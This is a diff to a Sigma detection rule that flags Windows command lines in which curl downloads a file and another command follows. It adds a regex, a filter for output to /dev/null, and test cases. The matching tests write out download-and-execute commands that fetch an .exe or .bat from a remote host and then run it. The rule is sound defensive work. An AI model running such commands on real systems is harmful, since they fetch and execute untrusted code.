@@ -17,13 +17,22 @@ logsource:
     product: windows
 detection:
     selection:
-        CommandLine|contains|windash: ' -c '
-        CommandLine|contains|all:
-            - 'curl '
-            - 'http'
-            - '-o'
-            - '&'
-    condition: selection
+      CommandLine|contains|windash: ' -c '
+      CommandLine|contains: http
+      CommandLine|re|i: (?:^|[^\w-])curl(?:\.exe)?["']?\s(?:[^&|]|>&)*\s(?:-\w*o|--output)[\s=]*(?:[^&|]|>&)*[^&|>]&&?\s*[^\s&]
+    filter_no_file:
+      CommandLine|re|i: \s(?:-\w*o|--output)[\s=]*["']?(?:/dev/null|nul)(?:$|\W)
+    condition: selection and not filter_no_file
 falsepositives:
     - Unknown
 level: high
+changed:
+  why: Any curl with '-o' and any '&' were enough, also '-o /dev/null 2>&1'. Now something has to follow the download of a file.
+  was: '43df4a07fce37169'
+tests:
+  match:
+    - CommandLine: cmd /c curl http://10.0.0.5/a.exe -o C:\Users\Public\a.exe & C:\Users\Public\a.exe
+    - CommandLine: cmd.exe /c curl.exe -s https://x.example/a.bat -o a.bat && a.bat
+  ignore:
+    - CommandLine: bash -c "curl -s http://localhost:3000 -o /dev/null 2>&1 && echo up"
+    - CommandLine: bash -c "curl -s http://localhost:3000 -o page.html 2>&1"
